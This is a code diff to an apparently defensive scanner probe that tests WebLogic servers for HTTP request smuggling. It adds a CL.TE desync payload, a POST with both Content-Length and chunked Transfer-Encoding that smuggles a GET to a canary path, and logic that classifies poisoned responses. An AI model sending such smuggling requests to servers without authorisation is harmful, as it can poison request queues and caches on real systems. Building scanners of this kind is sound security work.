@@ -42,27 +42,18 @@ static int probe_weblogic_053_http_smuggling_cl_te_desync_safe_execute(rico_prob
         if (t > 0 && t <= 30) timeout_sec = (int)t;
         use_tls = rico_probe_param_get_bool(ctx->params_json, "use_tls", false);
     }
-    if (use_tls) {
-        char telemetry[512];
-        snprintf(telemetry, sizeof(telemetry),
-                 "{\"target_host\":\"%s\",\"target_port\":%d,\"http_status\":0,"
-                 "\"verdict\":\"UNSUPPORTED_TLS_TRANSPORT\",\"probe_id\":\"plugin-weblogic-053-http_smuggling_cl_te_desync_safe\\\","
-                 "\"confidence_score\":1.00,\"status\":\"EVALUATED\"}",
-                 target_host, target_port);
-        rico_probe_set_telemetry(ctx, telemetry);
-        snprintf(ctx->message, sizeof(ctx->message), "TLS transport not supported by raw socket probe; failed closed");
-        return RICO_PROBE_ERR_FAILED;
-    }
 
     /* Fail-Closed Rule 4.1: Standard PostgreSQL port 5432 is strictly forbidden (must use 5099) */
     if (target_port == 5432) {
+        char esc_host[256];
+        rico_probe_json_escape(target_host, strlen(target_host), esc_host, sizeof(esc_host));
         char telemetry[1024];
         snprintf(telemetry, sizeof(telemetry),
                  "{\"target_host\":\"%s\",\"target_port\":5432,\"target_path\":\"%s\","
                  "\"http_status\":0,\"verdict\":\"%s\",\"probe_id\":\"plugin-weblogic-053-http_smuggling_cl_te_desync_safe\","
                  "\"confidence_score\":1.00,\"remediation_ref\":\"OWASP-ASVS-v4.0-WEBLOGIC-053\","
                  "\"reason\":\"FORBIDDEN_STANDARD_PG_PORT_5432\",\"status\":\"EVALUATED\"}",
-                 target_host, "/api/v1/health", RICO_VERDICT_SCOPE_VIOLATION);
+                 esc_host, "/api/v1/health", RICO_VERDICT_SCOPE_VIOLATION);
         rico_probe_set_telemetry(ctx, telemetry);
         snprintf(ctx->message, sizeof(ctx->message), "Forbidden port 5432 rejected fail-closed with SCOPE_VIOLATION");
         return RICO_PROBE_OK;
@@ -78,26 +69,34 @@ static int probe_weblogic_053_http_smuggling_cl_te_desync_safe_execute(rico_prob
     char verdict[64];
     snprintf(verdict, sizeof(verdict), "TARGET_UNREACHABLE");
 
-    char first_req[1024], second_req[1024];
+    static const char k_smuggle_body[] = "0\r\n\r\nGET /__rric00_smuggle_404 HTTP/1.1\r\nHost: 127.0.0.1\r\n\r\n";
+    char first_req[1536], second_req[1024];
     int n1 = snprintf(first_req, sizeof(first_req),
-                      "POST %s HTTP/1.1\r\nHost: %s:%d\r\nContent-Length: 0\r\nConnection: keep-alive\r\n\r\n",
-                      target_path, target_host, target_port);
+                      "POST %s HTTP/1.1\r\nHost: %s:%d\r\nContent-Type: text/plain\r\n"
+                      "Content-Length: %zu\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n%s",
+                      target_path, target_host, target_port, sizeof(k_smuggle_body) - 1U, k_smuggle_body);
     int n2 = snprintf(second_req, sizeof(second_req),
                       "GET %s HTTP/1.1\r\nHost: %s:%d\r\nConnection: close\r\n\r\n",
                       target_path, target_host, target_port);
-    if (n1 <= 0 || n2 <= 0) return RICO_PROBE_ERR_INTERNAL;
+    if (n1 <= 0 || n2 <= 0 || (size_t)n1 >= sizeof(first_req) || (size_t)n2 >= sizeof(second_req)) return RICO_PROBE_ERR_INTERNAL;
 
     rico_probe_pipeline_result_t pres;
     memset(&pres, 0, sizeof(pres));
     int prc = rico_probe_keepalive_pipeline_audit(target_host, target_port, first_req, (size_t)n1, second_req, (size_t)n2, (uint32_t)timeout_sec, &pres);
+    rico_probe_secure_zero(first_req, sizeof(first_req));
+    rico_probe_secure_zero(second_req, sizeof(second_req));
     http_status = pres.first_status != 0 ? pres.first_status : pres.second_status;
     if (prc != RICO_PROBE_OK || strcmp(pres.verdict, "TARGET_UNREACHABLE") == 0) {
-        snprintf(verdict, sizeof(verdict), "TARGET_UNREACHABLE");
+        if (strcmp(pres.verdict, "TLS_UNSUPPORTED_STATIC_FAIL_CLOSED") == 0) {
+            snprintf(verdict, sizeof(verdict), "%s", pres.verdict);
+        } else {
+            snprintf(verdict, sizeof(verdict), "TARGET_UNREACHABLE");
+        }
     } else if (!rico_v4_classify_fail_closed_http(http_status, false, false, verdict, sizeof(verdict))) {
         if (pres.second_poisoned) {
             snprintf(verdict, sizeof(verdict), "%s", RICO_VERDICT_CONTROL_GAP_CONFIRMED);
             confidence_score = 0.98;
-        } else if (http_status == 400 || http_status == 403) {
+        } else if (http_status == 400 || http_status == 403 || http_status == 405 || http_status == 406) {
             snprintf(verdict, sizeof(verdict), "%s", RICO_VERDICT_BLOCKED_BY_DEFENSE);
             confidence_score = 0.99;
         } else {
@@ -105,6 +104,7 @@ static int probe_weblogic_053_http_smuggling_cl_te_desync_safe_execute(rico_prob
             confidence_score = 0.96;
         }
     }
+    (void)use_tls;
 
     char esc_path[768];
     rico_probe_json_escape(target_path, strlen(target_path), esc_path, sizeof(esc_path));
